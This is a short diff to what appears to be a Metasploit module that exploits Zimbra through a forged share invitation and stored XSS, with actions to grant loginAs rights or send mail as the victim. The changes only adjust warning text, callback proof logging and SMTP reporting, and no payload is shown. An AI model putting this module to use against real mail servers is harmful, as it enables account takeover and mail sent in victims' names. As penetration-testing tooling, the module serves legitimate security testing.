@@ -129,7 +129,7 @@ class MetasploitModule < Msf::Auxiliary
     elsif zimbra_xss_action?
       @mailbox_reported = false
       print_warning("If the result is interrupted, inspect the loginAs permission for #{datastore['GRANTEE']} before retrying") if action.name == 'GRANT_LOGINAS'
-      print_warning("If the result is interrupted, inspect Sent and #{datastore['RECIPIENT']} before retrying") if action.name == 'SEND_MAIL'
+      print_warning("If the result is interrupted, establish that the send has settled, then inspect Sent and #{datastore['RECIPIENT']} before retrying") if action.name == 'SEND_MAIL'
       deliver_stage(zimbra_xss_start)
       print_status("Waiting for the recipient to click Accept Share in #{client_name} and complete the mailbox operation")
       result = zimbra_xss_wait
@@ -183,8 +183,7 @@ class MetasploitModule < Msf::Auxiliary
         @callback_received = true
         user_agent = request.headers['User-Agent'].to_s
         proof = "#{client_name} forged-share JavaScript callback received from #{cli.peerhost}"
-        proof << " with #{user_agent}" unless user_agent.blank?
-        print_good(proof)
+        print_good(user_agent.blank? ? proof : "#{proof} with #{user_agent.dump}")
         begin
           report_browser_execution(cli, request, proof)
         rescue StandardError => e
@@ -347,7 +346,7 @@ class MetasploitModule < Msf::Auxiliary
     end
     fail_with(Failure::UnexpectedReply, "SMTP delivery returned #{response.lines.last.to_s.strip.dump}") unless response.start_with?('250')
 
-    report_service(host: rhost, port: rport, proto: 'tcp', name: 'smtp')
+    zimbra_xss_report_smtp_acceptance
     print_good("SMTP accepted the forged share invitation (#{response.lines.last.to_s.strip.dump})")
   end
 
